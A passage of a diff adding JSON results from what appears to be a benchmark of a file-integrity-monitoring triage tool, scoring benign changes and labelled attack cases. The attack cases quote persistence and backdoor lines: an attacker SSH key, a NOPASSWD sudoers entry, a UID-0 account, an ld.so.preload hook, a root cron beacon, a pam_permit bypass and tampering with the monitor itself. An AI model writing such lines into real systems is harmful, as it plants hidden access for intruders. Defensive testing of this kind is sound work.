+        "path": "/etc/myapp.conf",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.13
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/myapp.conf",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/myapp.conf",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.21
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B38",
+  "label": "benign",
+  "group": "residual",
+  "desc": "vendor apt repository added",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/etc/apt/sources.list.d/vendor.list",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc/apt/sources.list.d",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list.d/vendor.list",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       },
+       {
+        "path": "/etc/apt/sources.list.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list.d/vendor.list",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "added deb +'deb [signed-by=/usr/share/keyrings/vendor.gpg] https://re...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       },
+       {
+        "path": "/etc/apt/sources.list.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list.d/vendor.list",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "added deb +'deb [signed-by=/usr/share/keyrings/vendor.gpg] https://re...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.52
+       },
+       {
+        "path": "/etc/apt/sources.list.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list.d/vendor.list",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "added deb +'deb [signed-by=/usr/share/keyrings/vendor.gpg] https://re...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       },
+       {
+        "path": "/etc/apt/sources.list.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B19",
+  "label": "benign",
+  "group": "residual",
+  "desc": "editor backup file left behind (sshd_config.bak)",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/etc/ssh/sshd_config.bak",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc/ssh",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 20.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config.bak",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       },
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config.bak",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.13
+       },
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 11.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config.bak",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       },
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config.bak",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       },
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M01",
+  "label": "attack",
+  "group": "persistence",
+  "desc": "root authorized_keys: attacker key appended (T1098.004)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/root/.ssh/authorized_keys",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 18.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.23
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 20.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttackerKey0000 +'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerK...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 19.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "critical",
+        "why": [
+         "added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttackerKey0000 +'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerK...' [authkeys-any,authkeys-root] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.43
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 19.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "critical",
+        "why": [
+         "added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttackerKey0000 +'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerK...' [authkeys-any,authkeys-root] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M02",
+  "label": "attack",
+  "group": "privesc",
+  "desc": "sudoers: NOPASSWD backdoor user (T1548.003)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.2
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added backdoor +'backdoor ALL=(ALL) NOPASSWD: ALL' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added backdoor +'backdoor ALL=(ALL) NOPASSWD: ALL' [sudo-nopasswd] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added backdoor +'backdoor ALL=(ALL) NOPASSWD: ALL' [sudo-nopasswd] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M03",
+  "label": "attack",
+  "group": "persistence",
+  "desc": "passwd: extra UID-0 account (T1136.001)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/passwd",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 19.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.22
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 17.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "added toor +'toor:x:0:0:root:/root:/bin/bash' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.41
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "critical",
+        "why": [
+         "added toor +'toor:x:0:0:root:/root:/bin/bash' [passwd-new-account,passwd-uid0] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.48
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 17.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "critical",
+        "why": [
+         "added toor +'toor:x:0:0:root:/root:/bin/bash' [passwd-new-account,passwd-uid0] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.55
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M04",
+  "label": "attack",
+  "group": "persistence",
+  "desc": "ld.so.preload created + hook library (T1574.006)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/etc/ld.so.preload",
+      "dir": false
+     },
+     {
+      "kind": "added",
+      "path": "/tmp/.libhook.so",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc",
+      "dir": true
+     },
+     {
+      "kind": "modified",
+      "path": "/tmp",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 22.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ld.so.preload",
+        "tier": "critical",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.19
+       },
+       {
+        "path": "/tmp/.libhook.so",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.16
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 22.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ld.so.preload",
+        "tier": "critical",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.17
+       },
+       {
+        "path": "/tmp/.libhook.so",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ld.so.preload",
+        "tier": "critical",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       },
+       {
+        "path": "/tmp/.libhook.so",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.17
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ld.so.preload",
+        "tier": "critical",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.15
+       },
+       {
+        "path": "/tmp/.libhook.so",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.22
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       },
+       {
+        "path": "/tmp",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.01
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M05",
+  "label": "attack",
+  "group": "persistence",
+  "desc": "cron.d beacon (T1053.003)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/etc/cron.d/.sys-update",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc/cron.d",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 18.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/.sys-update",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.17
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/.sys-update",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "added job +'* * * * * root /tmp/.x/beacon.sh' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 18.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/.sys-update",
+        "tier": "critical",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "added job +'* * * * * root /tmp/.x/beacon.sh' [cron-malicious-looking,cron-new-or-changed] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/.sys-update",
+        "tier": "critical",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "added job +'* * * * * root /tmp/.x/beacon.sh' [cron-malicious-looking,cron-new-or-changed] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M06",
+  "label": "attack",
+  "group": "persistence",
+  "desc": "PAM: pam_permit inserted in sshd (T1556.003)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/pam.d/sshd",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "alert",
+        "why": [
+         "added auth +'auth sufficient pam_permit.so' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "critical",
+        "why": [
+         "added auth +'auth sufficient pam_permit.so' [pam-any,pam-bypass] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.42
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "critical",
+        "why": [
+         "added auth +'auth sufficient pam_permit.so' [pam-any,pam-bypass] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.44
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M07",
+  "label": "attack",
+  "group": "defense",
+  "desc": "sshd PermitRootLogin -> yes",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 21.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 22.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.98
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 22.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 1.07
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 22.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 1.11
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M08",
+  "label": "attack",
+  "group": "fim-tamper",
+  "desc": "Tripwire policy edited to exclude /etc/ssh (T1562.001)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/tripwire/twpol.txt",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/tripwire/twpol.txt",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.17
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/tripwire/twpol.txt",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.1
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/tripwire/twpol.txt",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.1
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/tripwire/twpol.txt",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.1
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M09",
+  "label": "attack",
+  "group": "fim-tamper",
+  "desc": "Tripwire database overwritten (T1562.001)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/var/lib/tripwire/vm.twd",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/var/lib/tripwire/vm.twd",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/var/lib/tripwire/vm.twd",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 13.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/var/lib/tripwire/vm.twd",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.09
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/var/lib/tripwire/vm.twd",
+        "tier": "critical",
+        "why": [
+         "protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.09
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M10",
+  "label": "attack",
+  "group": "fim-tamper",
+  "desc": "fimtriage rules edited to suppress everything",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/fimtriage/rules.yaml",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.8,
+      "tamper": "layer file modified: rules.yaml",
+      "events": [
+       {
+        "path": "/etc/fimtriage/rules.yaml",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (layer file modified: rules.yaml); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.2,
+      "tamper": "layer file modified: rules.yaml",
+      "events": [
+       {
+        "path": "/etc/fimtriage/rules.yaml",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (layer file modified: rules.yaml); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.9,
+      "tamper": "layer file modified: rules.yaml",
+      "events": [
+       {
+        "path": "/etc/fimtriage/rules.yaml",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (layer file modified: rules.yaml); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.1,
+      "tamper": "layer file modified: rules.yaml",
+      "events": [
+       {
+        "path": "/etc/fimtriage/rules.yaml",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (layer file modified: rules.yaml); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M11",
+  "label": "attack",
+  "group": "fim-tamper",
+  "desc": "snapshot index rewritten so the sshd change vanishes",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 21.0,
+      "tamper": "snapshot index signature mismatch",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (snapshot index signature mismatch); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.1,
+      "tamper": "snapshot index signature mismatch",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (snapshot index signature mismatch); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.9,
+      "tamper": "snapshot index signature mismatch",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (snapshot index signature mismatch); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 12.7,
+      "tamper": "snapshot index signature mismatch",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "fimtriage integrity failure (snapshot index signature mismatch); refusing to suppress anything"
+        ],
+        "tier0": "",
+        "ms": 0.0
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "M12",
+  "label": "attack",
+  "group": "execution",
+  "desc": "monitor.py: os.system(curl|sh) added (T1059.006)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert",
